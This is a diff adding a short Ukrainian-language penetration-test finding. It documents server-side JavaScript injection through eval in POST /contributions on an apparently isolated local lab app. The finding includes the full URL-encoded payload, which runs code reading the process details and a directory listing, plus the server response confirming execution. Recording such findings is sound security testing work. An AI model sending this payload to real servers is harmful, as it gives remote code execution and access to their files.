@@ -1,0 +1,18 @@
+V-01. Ін'єкція серверного JavaScript (eval) у POST /contributions
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:10.434Z
+
+Запит:
+POST /contributions HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AFZidfv…
+Content-Type: application/x-www-form-urlencoded
+
+preTax=%28function%28%29%7Bres.setHeader%28%27X-Proof%27%2C%27node+%27%2Bprocess.version%2B%27+pid%3D%27%2Bprocess.pid%2B%27+files%3D%27%2Brequire%28%27fs%27%29.readdirSync%28%27.%27%29.slice%280%2C6%29.join%28%27%2C%27%29%29%3Breturn+1%7D%29%28%29&afterTax=1&roth=1
+
+Відповідь:
+HTTP/1.1 200
+x-proof: node v12.22.12 pid=3715 files=.dockerignore,.github,.gitignore,.jshintignore,.jshintrc,.travis.yml
+content-type: text/html; charset=utf-8
+
+Contributions updated successfully.
